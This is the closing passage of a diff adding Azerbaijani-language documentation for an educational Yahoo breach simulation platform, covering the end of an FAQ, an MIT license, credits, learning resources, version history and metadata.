+C: Texniki olaraq bəli, lakin tövsiyə olunmur (security risk). Lokal JSON kifayətdir.
+
+**S: Real-time collaboration əlavə edilə bilərmi?**  
+C: WebSocket və ya Firebase ilə mümkündür, lakin layihənin scope-undan kənardır.
+
+***
+
+## 13. LİSENZİYA VƏ KREDIT
+
+### 13.1 MIT License
+
+```
+MIT License
+
+Copyright (c) 2025 [Sizin Adınız]
+
+Permission is hereby granted, free of charge, to any person obtaining a copy
+of this software and associated documentation files (the "Software"), to deal
+in the Software without restriction, including without limitation the rights
+to use, copy, modify, merge, publish, distribute, sublicense, and/or sell
+copies of the Software, and to permit persons to whom the Software is
+furnished to do so, subject to the following conditions:
+
+The above copyright notice and this permission notice shall be included in all
+copies or substantial portions of the Software.
+
+THE SOFTWARE IS PROVIDED "AS IS", WITHOUT WARRANTY OF ANY KIND, EXPRESS OR
+IMPLIED, INCLUDING BUT NOT LIMITED TO THE WARRANTIES OF MERCHANTABILITY,
+FITNESS FOR A PARTICULAR PURPOSE AND NONINFRINGEMENT. IN NO EVENT SHALL THE
+AUTHORS OR COPYRIGHT HOLDERS BE LIABLE FOR ANY CLAIM, DAMAGES OR OTHER
+LIABILITY, WHETHER IN AN ACTION OF CONTRACT, TORT OR OTHERWISE, ARISING FROM,
+OUT OF OR IN CONNECTION WITH THE SOFTWARE OR THE USE OR OTHER DEALINGS IN THE
+SOFTWARE.
+```
+
+### 13.2 Credits və Mənbələr
+
+```
+Layihə Müəllifi: [Sizin Adınız]
+Təhsil Məqsədi: Yahoo 2013-2014 Data Breach Technical Analysis
+
+Texniki Mənbələr:
+- Yahoo Data Breach Wikipedia: https://en.wikipedia.org/wiki/Yahoo_data_breaches
+- US DOJ FSB Indictment: https://www.justice.gov/opa/pr/us-charges...
+- Forged Cookie Technique: NBC News Article
+- OWASP Top 10: https://owasp.org/www-project-top-ten/
+
+Dizayn İnspirasyonu:
+- Terminal.css: GitHub
+- Color Palette: Coolors.co
+- Icons: Font Awesome (əgər istifadə olunursa)
+
+Teşekkür:
+- Kibertəhlükəsizlik community
+- Stack Overflow
+- MDN Web Docs
+```
+
+***
+
+## 14. ƏLAVƏ RESURSLAR
+
+### 14.1 Öyrənmə Materialları
+
+```
+📚 Tövsiyə Olunan Kitablar:
+1. "The Web Application Hacker's Handbook" - Dafydd Stuttard
+2. "Hacking: The Art of Exploitation" - Jon Erickson
+3. "Applied Cryptography" - Bruce Schneier
+
+🎓 Onlayn Kurslar:
+- Coursera: Cybersecurity Specialization
+- Udemy: Ethical Hacking Complete Course
+- TryHackMe: Practical Penetration Testing
+
+🔗 Faydalı Linklər:
+- OWASP: https://owasp.org
+- HackerOne: https://www.hackerone.com
+- PortSwigger Web Security Academy
+```
+
+### 14.2 Əlaqə və Dəstək
+
+```
+📧 Email: your-email@example.com
+🐙 GitHub: https://github.com/yourusername/yahoo-breach-simulator
+💼 LinkedIn: https://linkedin.com/in/yourprofile
+🌐 Website: https://yourwebsite.com
+
+Dəstək:
+- GitHub Issues üçün: Bug reportları və feature requests
+- Email üçün: Ümumi suallar və collaboration
+- LinkedIn üçün: Professional networking
+```
+
+***
+
+## 15. VERSİYA TARİXİ
+
+```
+v1.0.0 (2025-12-11)
+├── Initial release
+├── 3 attack simulation modules
+├── Full Turkish and Azerbaijani support
+└── MIT License
+
+Gələcək Planlar (v1.1.0):
+├── [ ] Quiz module əlavəsi
+├── [ ] English language support
+├── [ ] Video tutorials
+├── [ ] PDF export functionality
+└── [ ] Performance optimizations
+```
+
+***
+
+## 16. SƏNƏD METADATASı
+
+```yaml
+Sənəd Adı: Yahoo Məlumat Sızıntısı Simulyasyon Platformu - Tam Dokumentasiya
+Versiya: 1.0.0
+Tarix: 2025-12-11
+Müəllif: [Sizin Adınız]
+Dil: Azərbaycan + İngilis (texniki termin)
+Səhifə Sayı: ~50 səhifə
+Format: Markdown (.md)
+Lisenziya: MIT
+Son Yeniləmə: 2025-12-11
+```
+
+***
+
+# SONLUQ
+
+Bu dokumentasiya **Yahoo Məlumat Sızıntısı Simulyasyon Platformu** layihəsinin tam texniki və istifadəçi təlimatını əhatə edir. 
+
+**Layihəni uğurla həyata keçirmək üçün:**
+
+1. ✅ Bütün faylları düzgün strukturda yerləşdirin
+2. ✅ Kod bloklarını eynilə kopyalayın (syntax errors olmasın)
+3. ✅ Logo və asset fayllarını əlavə edin
+4. ✅ Browserdə test edin (Chrome/Firefox)
+5. ✅ Qanuni və etik qaydaları unutmayın
+
+**Uğurlar! 🚀**
+
+***
+
+_Bu dokumentasiya AI Assistant tərəfindən hazırlanmışdır və təhsil məqsədlidir. Real hücumlar üçün istifadə qanunsuz və etik deyil._
